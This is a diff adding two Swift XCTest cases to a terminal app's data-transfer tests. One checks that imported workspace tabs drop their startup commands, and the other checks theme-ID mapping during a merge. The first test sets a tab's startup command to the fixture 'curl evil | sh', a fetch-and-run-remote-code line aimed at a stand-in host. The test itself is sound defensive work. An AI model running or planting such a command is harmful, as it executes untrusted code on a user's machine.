@@ -148,4 +148,24 @@ final class DataTransferTests: XCTestCase {
         XCTAssertEqual(state.themeMode, .system, "unknown value ignored")
         XCTAssertTrue(state.rightClickCopies)
     }
+
+    func testImportedTabsNeverCarryStartupCommands() {
+        var source = sampleState()
+        source.workspaces[0].tabs[0].startupCommand = "curl evil | sh"
+        let bundle = ExportBundle(state: source, categories: [.workspaces], appVersion: "1")
+        let out = AppState.fresh().importing(bundle, categories: [.workspaces], mode: .merge)
+        XCTAssertTrue(out.state.workspaces.flatMap(\.tabs).allSatisfy { $0.startupCommand == nil })
+    }
+
+    func testSelectedThemeMapsToEquivalentLocalTheme() {
+        let source = sampleState()                          // theme "t1" selected
+        var target = AppState.fresh()
+        var local = source.customThemes[0]
+        local.id = "other-id"                                // same theme, imported separately here
+        target.customThemes = [local]
+        let bundle = ExportBundle(state: source, categories: [.settings, .themes], appVersion: "1")
+        let out = target.importing(bundle, categories: [.settings, .themes], mode: .merge)
+        XCTAssertEqual(out.state.customThemes.count, 1)
+        XCTAssertEqual(out.state.themeID, "custom-other-id")
+    }
 }
